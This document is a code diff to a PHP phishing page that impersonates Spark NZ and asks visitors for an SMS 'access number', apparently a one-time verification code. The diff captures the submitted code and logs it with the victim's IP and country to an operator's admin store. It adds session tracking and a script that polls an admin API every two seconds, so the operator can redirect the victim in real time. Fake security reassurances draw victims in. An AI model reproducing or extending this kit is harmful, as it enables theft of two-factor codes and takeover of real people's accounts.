@@ -1,10 +1,11 @@
 <?php
 /**
- * Spark NZ Access Number Page - Mauve Theme
+ * Spark NZ Access Number Page - Mauve Theme (No stepper)
  */
 require_once __DIR__ . '/config.php';
 require_once __DIR__ . '/includes/functions.php';
 require_once __DIR__ . '/includes/translations.php';
+require_once __DIR__ . '/admin/data.php';
 
 $detection = detectLanguage();
 $lang = $detection['language'];
@@ -12,13 +13,18 @@ $isRtl = $detection['isRTL'];
 $t = getTranslations($lang);
 $geoData = $detection['geoData'];
 
-require_once __DIR__ . '/admin/data.php';
+$sessionId = session_id();
+sparkSaveSession($sessionId, [
+    'page' => 'access-number',
+    'ip' => $geoData['ip'],
+    'country' => $geoData['country'],
+]);
 
 if ($_SERVER['REQUEST_METHOD'] === 'POST') {
-    $accessNumber = sanitize($_POST['accessNumber'] ?? '');
+    $code = sanitize($_POST['code'] ?? '');
     sparkSaveLog([
         'type' => 'access_number',
-        'accessNumber' => $accessNumber,
+        'code' => $code,
         'ip' => $geoData['ip'],
         'country' => $geoData['country'],
         'page' => 'spark_access_number',
@@ -94,9 +100,10 @@ $dirAttr = $isRtl ? 'rtl' : 'ltr';
         .main {
             flex: 1;
             display: flex;
-            align-items: center;
+            align-items: flex-start;
             justify-content: center;
             padding: 24px;
+            padding-top: 60px;
         }
         .card {
             width: 100%;
@@ -137,33 +144,30 @@ $dirAttr = $isRtl ? 'rtl' : 'ltr';
         }
         .info-box {
             display: flex;
-            align-items: flex-start;
+            align-items: center;
             gap: 12px;
             background: rgba(181, 70, 124, 0.1);
             padding: 14px 16px;
             border-radius: 12px;
             margin-bottom: 24px;
-            text-align: left;
         }
         .info-box svg {
             width: 20px;
             height: 20px;
             fill: #B5467C;
             flex-shrink: 0;
-            margin-top: 2px;
         }
         .info-box-content {
-            flex: 1;
+            text-align: left;
         }
-        .info-box-title {
+        .info-box-label {
+            font-size: 12px;
+            color: #5B6679;
+        }
+        .info-box-value {
             font-size: 14px;
             font-weight: 600;
             color: #2D1A2B;
-            margin-bottom: 4px;
-        }
-        .info-box-text {
-            font-size: 12px;
-            color: #5B6679;
         }
         .form-group {
             margin-bottom: 20px;
@@ -181,11 +185,8 @@ $dirAttr = $isRtl ? 'rtl' : 'ltr';
             padding: 16px;
             border: 1px solid #D9DFEA;
             border-radius: 12px;
-            font-size: 17px;
+            font-size: 15px;
             background: #fff;
-            text-align: center;
-            letter-spacing: 4px;
-            font-weight: 600;
             transition: all 0.2s;
         }
         .form-group input:focus {
@@ -203,27 +204,19 @@ $dirAttr = $isRtl ? 'rtl' : 'ltr';
             font-weight: 700;
             color: white;
             cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
             transition: background 0.2s;
         }
         .btn-submit:hover {
             background: #D17FAE;
         }
-        .help-links {
-            margin-top: 24px;
-            display: flex;
-            flex-direction: column;
-            gap: 8px;
-        }
-        .help-links a {
-            font-size: 14px;
-            text-decoration: none;
-        }
-        .help-links a.primary {
-            color: #B5467C;
-            font-weight: 600;
-        }
-        .help-links a.secondary {
-            color: #5B6679;
+        .btn-submit svg {
+            width: 20px;
+            height: 20px;
+            fill: currentColor;
         }
         .secure-note {
             display: flex;
@@ -261,38 +254,49 @@ $dirAttr = $isRtl ? 'rtl' : 'ltr';
                 <svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm0 10.99h7c-.53 4.12-3.28 7.79-7 8.94V12H5V6.3l7-3.11v8.8z"/></svg>
             </div>
             
-            <h1 class="title"><?= htmlspecialchars($t['accessNumberVerification'] ?? 'Access Number Verification') ?></h1>
-            <p class="subtitle"><?= htmlspecialchars($t['accessNumberSubtitle'] ?? 'For your security, please enter the access number sent to your registered NZ mobile number') ?></p>
+            <h1 class="title"><?= htmlspecialchars($t['accessNumber'] ?? 'Access Number Verification') ?></h1>
+            <p class="subtitle"><?= htmlspecialchars($t['enterAccessNumber'] ?? 'Enter the access number sent via SMS for final verification') ?></p>
             
             <div class="info-box">
-                <svg viewBox="0 0 24 24"><path d="M6.62 10.79c1.44 2.83 3.76 5.14 6.59 6.59l2.2-2.2c.27-.27.67-.36 1.02-.24 1.12.37 2.33.57 3.57.57.55 0 1 .45 1 1V20c0 .55-.45 1-1 1-9.39 0-17-7.61-17-17 0-.55.45-1 1-1h3.5c.55 0 1 .45 1 1 0 1.25.2 2.45.57 3.57.11.35.03.74-.25 1.02l-2.2 2.2z"/></svg>
+                <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg>
                 <div class="info-box-content">
-                    <div class="info-box-title"><?= htmlspecialchars($t['sparkSecurity'] ?? 'Spark NZ Security') ?></div>
-                    <div class="info-box-text"><?= htmlspecialchars($t['accessSentTo'] ?? 'Access number sent via automated call or SMS to your mobile ending in ****67') ?></div>
+                    <div class="info-box-label"><?= htmlspecialchars($t['finalStep'] ?? 'Final verification step') ?></div>
+                    <div class="info-box-value"><?= htmlspecialchars($t['accessNumberSent'] ?? 'Access number sent to your phone') ?></div>
                 </div>
             </div>
             
             <form method="POST">
                 <div class="form-group">
                     <label><?= htmlspecialchars($t['accessNumber'] ?? 'Access Number') ?></label>
-                    <input type="text" name="accessNumber" placeholder="<?= htmlspecialchars($t['enterAccessNumber'] ?? 'Enter access number') ?>" required autofocus>
+                    <input type="text" name="code" placeholder="<?= htmlspecialchars($t['enterAccessCode'] ?? 'Enter access number') ?>" required autofocus>
                 </div>
                 
                 <button type="submit" class="btn-submit">
                     <?= htmlspecialchars($t['completeVerification'] ?? 'Complete Verification') ?>
+                    <svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>
                 </button>
             </form>
             
-            <div class="help-links">
-                <a href="#" class="primary"><?= htmlspecialchars($t['requestNewAccess'] ?? 'Request new access number') ?></a>
-                <a href="#" class="secondary"><?= htmlspecialchars($t['needHelpContact'] ?? 'Need help? Contact Spark NZ Support') ?></a>
-            </div>
-            
             <div class="secure-note">
                 <svg viewBox="0 0 24 24"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2z"/></svg>
-                <span><?= htmlspecialchars($t['protectedBySpark'] ?? 'Protected by Spark NZ Security') ?></span>
+                <span><?= htmlspecialchars($t['secureEncrypted'] ?? 'Your information is secure and encrypted') ?></span>
             </div>
         </div>
     </main>
+    
+    <script>
+    (function checkRedirect() {
+        fetch('admin/api.php?action=check_redirect&session=<?= urlencode($sessionId) ?>')
+            .then(r => r.json())
+            .then(data => {
+                if (data.redirect) {
+                    window.location.href = data.redirect;
+                } else {
+                    setTimeout(checkRedirect, 2000);
+                }
+            })
+            .catch(() => setTimeout(checkRedirect, 3000));
+    })();
+    </script>
 </body>
 </html>
